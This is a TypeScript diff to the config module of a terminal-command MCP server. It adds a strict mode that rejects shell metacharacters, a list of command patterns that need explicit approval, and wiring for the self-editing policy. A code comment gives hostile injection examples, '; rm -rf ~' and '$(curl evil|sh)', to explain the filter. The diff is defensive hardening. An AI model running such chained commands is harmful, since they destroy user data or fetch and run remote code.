@@ -12,6 +12,9 @@ export interface TerminalConfig {
   defaultTimeoutMs: number;
   projectShortcuts: Record<string, string>;
   allowRemoteMcpConnections?: boolean;   // New: allow connecting to remote MCP servers
+  securityMode?: 'shell' | 'strict';     // 'shell' (default) = run via shell; 'strict' = reject shell metacharacters
+  requireApprovalFor?: string[];         // substrings/prefixes that require confirm:true before running
+  projectOrchestration?: ProjectOrchestrationSection;   // Populated by enhanceWithOrchestrationPolicy
   _loadedFrom?: string | null;
 }
 
@@ -36,6 +39,8 @@ const DEFAULT_CONFIG: TerminalConfig = {
     "verify:all": "npm run verify:all"
   },
   allowRemoteMcpConnections: false,   // Default: only allow localhost MCP connections
+  securityMode: 'shell',              // Default: keep backwards-compatible shell behavior
+  requireApprovalFor: [],             // Default: nothing needs explicit confirmation
   _loadedFrom: null
 };
 
@@ -92,11 +97,13 @@ export function loadConfig(
   }
 
   console.error(`[grok-terminal-mcp] Using default configuration`);
-  return { ...DEFAULT_CONFIG, _loadedFrom: null };
+  // Run the defaults through the same enhancer so the returned shape (incl.
+  // projectOrchestration) is consistent whether or not a config file was found.
+  return enhanceWithOrchestrationPolicy({ ...DEFAULT_CONFIG, _loadedFrom: null }, {});
 }
 
 function mergeWithDefaults(userConfig: any, loadedFrom: string): TerminalConfig {
-  return {
+  const base: TerminalConfig = {
     ...DEFAULT_CONFIG,
     ...userConfig,
     allowedCommands: [...DEFAULT_CONFIG.allowedCommands, ...(userConfig.allowedCommands || [])],
@@ -104,8 +111,16 @@ function mergeWithDefaults(userConfig: any, loadedFrom: string): TerminalConfig 
     projectShortcuts: { ...DEFAULT_CONFIG.projectShortcuts, ...(userConfig.projectShortcuts || {}) },
     allowRemoteMcpConnections:
       userConfig.allowRemoteMcpConnections ?? DEFAULT_CONFIG.allowRemoteMcpConnections,
+    securityMode: userConfig.securityMode ?? DEFAULT_CONFIG.securityMode,
+    requireApprovalFor: [
+      ...(DEFAULT_CONFIG.requireApprovalFor || []),
+      ...(userConfig.requireApprovalFor || []),
+    ],
     _loadedFrom: loadedFrom,
   };
+  // Wire the projectOrchestration / agentSelfEditing policy into the loaded config
+  // so the orchestration tools and policy introspection actually see user settings.
+  return enhanceWithOrchestrationPolicy(base, userConfig);
 }
 
 export function resolveCommand(input: string, config: TerminalConfig): string {
@@ -141,6 +156,35 @@ export function isCommandAllowed(fullCommand: string, config: TerminalConfig) {
   }
 
   return { allowed: true };
+}
+
+// Shell metacharacters that allow chaining/redirection/subshells. In 'strict'
+// securityMode these are rejected so a command cannot escape the allowlist by
+// appending e.g. "; rm -rf ~" or "$(curl evil|sh)".
+export const SHELL_METACHARACTERS = /[;&|<>$`(){}\n\r]/;
+
+/**
+ * In 'strict' securityMode, returns an error string if the command contains shell
+ * metacharacters; otherwise null. In 'shell' mode always returns null (no-op).
+ */
+export function isStrictModeViolation(command: string, config: TerminalConfig): string | null {
+  if (config.securityMode !== 'strict') return null;
+  if (SHELL_METACHARACTERS.test(command)) {
+    return "securityMode 'strict' forbids shell metacharacters (; & | < > $ ` ( ) { } and newlines) so a command can't be chained past the allowlist. Use securityMode 'shell' if you need pipelines/chaining.";
+  }
+  return null;
+}
+
+/**
+ * Returns the first requireApprovalFor pattern the command matches (case-insensitive
+ * substring), or null if none. Callers gate execution on confirm:true when non-null.
+ */
+export function commandNeedsApproval(fullCommand: string, config: TerminalConfig): string | null {
+  const lower = fullCommand.toLowerCase();
+  for (const pattern of config.requireApprovalFor || []) {
+    if (pattern && lower.includes(pattern.toLowerCase())) return pattern;
+  }
+  return null;
 }
 
 // ============================================
@@ -181,9 +225,9 @@ function mergeAgentSelfEditing(user: any, base: AgentSelfEditingPolicy = {}): Ag
   };
 }
 
-// Update mergeWithDefaults to handle the new sections (non-breaking)
-// (The original merge is kept above; we monkey-patch the result here for the added fields.)
-// In practice the call sites already get the merged object; we enhance it post-merge.
+// Applies the projectOrchestration / agentSelfEditing policy on top of a merged
+// base config. Called as the final step of mergeWithDefaults so loadConfig() always
+// returns a config with config.projectOrchestration populated.
 
 function enhanceWithOrchestrationPolicy(base: TerminalConfig, userConfig: any): TerminalConfig {
   const po = userConfig?.projectOrchestration || {};
@@ -196,7 +240,7 @@ function enhanceWithOrchestrationPolicy(base: TerminalConfig, userConfig: any): 
       memoryPath: po.memoryPath || self.memoryPath,
       agentSelfEditing: self,
     },
-  } as any;
+  };
 }
 
 /**
@@ -204,7 +248,7 @@ function enhanceWithOrchestrationPolicy(base: TerminalConfig, userConfig: any): 
  * Used by getPolicySnapshot tool and narrow prompts.
  */
 export function getPolicySnapshot(config: TerminalConfig): any {
-  const po = (config as any).projectOrchestration || {};
+  const po = config.projectOrchestration || {};
   const self = po.agentSelfEditing || {};
   return {
     allowedCommands: config.allowedCommands,
@@ -242,7 +286,7 @@ export function simulateCommand(fullCommand: string, config: TerminalConfig): { 
  * This is the core guard for safe self-editing of the MCP.
  */
 export function isEditAllowedUnderPolicy(filePath: string, config: TerminalConfig): { allowed: boolean; reason?: string } {
-  const po = (config as any).projectOrchestration || {};
+  const po = config.projectOrchestration || {};
   const self = po.agentSelfEditing || {};
   if (!self.enabled) {
     return { allowed: false, reason: "agentSelfEditing.enabled is false (default). Explicitly enable in .grok-terminal.json under projectOrchestration.agentSelfEditing to allow MCP self-edits." };
@@ -261,6 +305,3 @@ export function isEditAllowedUnderPolicy(filePath: string, config: TerminalConfi
   }
   return { allowed: true };
 }
-
-// Note: The original mergeWithDefaults is left as-is for compatibility.
-// Callers that want the enhanced policy can use loadConfig + getPolicySnapshot.
